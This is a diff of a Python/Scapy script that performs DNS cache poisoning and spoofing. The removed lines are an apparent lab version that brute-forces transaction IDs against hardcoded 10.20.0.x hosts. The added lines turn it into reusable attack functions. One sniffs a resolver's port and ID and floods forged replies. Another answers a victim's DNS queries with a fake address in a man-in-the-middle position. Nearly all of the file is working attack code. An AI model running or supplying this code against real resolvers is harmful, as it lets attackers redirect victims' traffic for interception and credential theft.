@@ -1,59 +1,116 @@
-from scapy.all import *
-import socket, struct
+import time
+import socket
+from scapy.all import (
+    IP, UDP, DNS, DNSQR, DNSRR, send, sr1, sniff, conf, get_if_addr,
+)
 
-DNS_RES_IP = "10.20.0.50"
-DNS_AUTH_IP = "10.20.0.60"
-ATTACKER_IP = "10.20.0.99"
 
-DNS_RES_LISTEN_PORT = 53
-DNS_RES_QUERY_PORT = 1000
+def ask_resolver(domain: str, resolver_ip: str, timeout: int = 3):
+    ans = sr1(IP(dst=resolver_ip) / UDP(dport=53) /
+              DNS(rd=1, qd=DNSQR(qname=domain)),
+              timeout=timeout, verbose=0)
+    if ans and ans.haslayer(DNS) and ans[DNS].ancount:
+        an = ans[DNS].an
+        if hasattr(an, "rdata"):
+            return an.rdata
+    return None
 
-DNS_AUTH_LISTEN_PORT = 53
 
-TARGET_DOMAIN = "server.lab"
+def _spoof_reply(resolver_ip, auth_ip, sport, txid, domain, fake_ip, ttl=600):
+    return (IP(src=auth_ip, dst=resolver_ip) /
+            UDP(sport=53, dport=sport, chksum=0) /
+            DNS(id=txid, qr=1, qd=DNSQR(qname=domain),
+                an=DNSRR(rrname=domain, type="A", rdata=fake_ip, ttl=ttl)))
 
-def query_dns():
-    send(IP(dst = DNS_RES_IP)/ UDP(dport = DNS_RES_LISTEN_PORT)/ 
-    DNS(qd = DNSQR(qname = TARGET_DOMAIN),  rd = 1), verbose = 0)
-    
-def fake_reply(TXID : int):
-    reply = (IP (src = DNS_AUTH_IP, dst = DNS_RES_IP)/
-            UDP (sport = DNS_AUTH_LISTEN_PORT, dport = DNS_RES_QUERY_PORT, chksum = 0) /
-            DNS (id = TXID, qr = 1, qd = DNSQR (qname = TARGET_DOMAIN),
-            an = DNSRR(rrname = TARGET_DOMAIN, type = "A", rdata = ATTACKER_IP, ttl = 600)))
-    
-    return reply
-    
 
-def poison_dns_cache():
-    packet = bytearray(bytes(fake_reply(0)))  
-    
-    #IP Header = 20 bytes, UDP Header = 8 bytes, TXID is the first in the DNS Header
-    dns_txid_offset = 28                                 
+def poison_race(resolver_ip: str, auth_ip: str, domain: str, fake_ip: str,
+                src_port_hint: int | None = None, timeout: int = 5,
+                txid_window: int = 512) -> bool:
+    current = ask_resolver(domain, resolver_ip)
+    if current == fake_ip:
+        print(f"[*] {domain} already points to {fake_ip}")
+        return True
+    if current is not None:
+        print(f"[*] {domain} currently cached as {current}; forcing refresh")
 
-    dns_socket = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+    send(IP(dst=resolver_ip) / UDP(dport=53) /
+         DNS(rd=1, qd=DNSQR(qname=domain)), verbose=0)
 
-    #Makes the DNS Resolver find the ip for the domain
-    query_dns()
-    
-    #65536 TXIDs, one of them is the TXID of the communication between the res and auth
-    for TXID in range(65536):
-        packet[dns_txid_offset : dns_txid_offset + 2] = TXID.to_bytes(2, "big")  
-        dns_socket.sendto(packet, (DNS_RES_IP, 0))
-        
-    dns_socket.close()
+    captured = {}
 
-def check_cache():    
-    try:
-        resolved_ip = socket.gethostbyname(TARGET_DOMAIN)
-        print(f"{TARGET_DOMAIN} -> {resolved_ip}")
-    except Exception as exc:
-        print(f"{TARGET_DOMAIN} no answer")
-    
-def main():
-    poison_dns_cache()
-    check_cache()
-    
-if __name__ == "__main__":
-    main()
+    def cb(p):
+        if not (p.haslayer(UDP) and p.haslayer(DNS)):
+            return
+        if p[UDP].dport != 53:
+            return
+        if p[IP].src != resolver_ip or p[IP].dst != auth_ip:
+            return
+        dns = p[DNS]
+        if dns.qd is None:
+            return
+        qname = dns.qd.qname.decode(errors="ignore").rstrip(".")
+        if qname == domain:
+            captured["sport"] = p[UDP].sport
+            captured["txid"] = dns.id
 
+    sniff(iface=conf.iface,
+          filter=f"udp and src host {resolver_ip} and dst host {auth_ip} and dst port 53",
+          prn=cb, timeout=timeout, store=False)
+
+    sport = captured.get("sport", src_port_hint)
+    txid = captured.get("txid", 0)
+    if sport is None:
+        print("[-] could not observe resolver source port")
+        return False
+
+    base = bytearray(bytes(_spoof_reply(resolver_ip, auth_ip, sport, txid,
+                                        domain, fake_ip)))
+    txid_off = 28
+    s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+    half = txid_window // 2
+    for off in range(-half, half):
+        t = (txid + off) & 0xFFFF
+        base[txid_off:txid_off + 2] = t.to_bytes(2, "big")
+        s.sendto(base, (resolver_ip, 0))
+    s.close()
+
+    time.sleep(0.5)
+    got = ask_resolver(domain, resolver_ip)
+    return got == fake_ip
+
+
+def spoof_via_mitm(victim_ip: str, resolver_ip: str, domain: str, fake_ip: str,
+                   timeout: int = 10, ttl: int = 600) -> bool:
+    result = {"ok": False}
+
+    def cb(p):
+        if not (p.haslayer(IP) and p.haslayer(UDP) and p.haslayer(DNS)):
+            return
+        if p[IP].src != victim_ip or p[IP].dst != resolver_ip:
+            return
+        if p[UDP].dport != 53:
+            return
+        dns = p[DNS]
+        if dns.qr != 0 or dns.qd is None:
+            return
+        qname = dns.qd.qname.decode(errors="ignore").rstrip(".")
+        if qname != domain:
+            return
+        reply = (IP(src=resolver_ip, dst=victim_ip) /
+                 UDP(sport=53, dport=p[UDP].sport) /
+                 DNS(id=dns.id, qr=1, qd=DNSQR(qname=domain),
+                     an=DNSRR(rrname=domain, type="A", rdata=fake_ip, ttl=ttl)))
+        send(reply, verbose=0)
+        result["ok"] = True
+        print(f"[+] spoofed {domain} -> {fake_ip} to {victim_ip}")
+
+    print(f"[*] Waiting for {victim_ip} to query {domain} via {resolver_ip}...")
+    sniff(iface=conf.iface,
+          filter=f"udp port 53 and src host {victim_ip} and dst host {resolver_ip}",
+          prn=cb, stop_filter=lambda p: result["ok"],
+          timeout=timeout, store=False)
+    return result["ok"]
+
+
+def attacker_ip() -> str:
+    return get_if_addr(conf.iface)
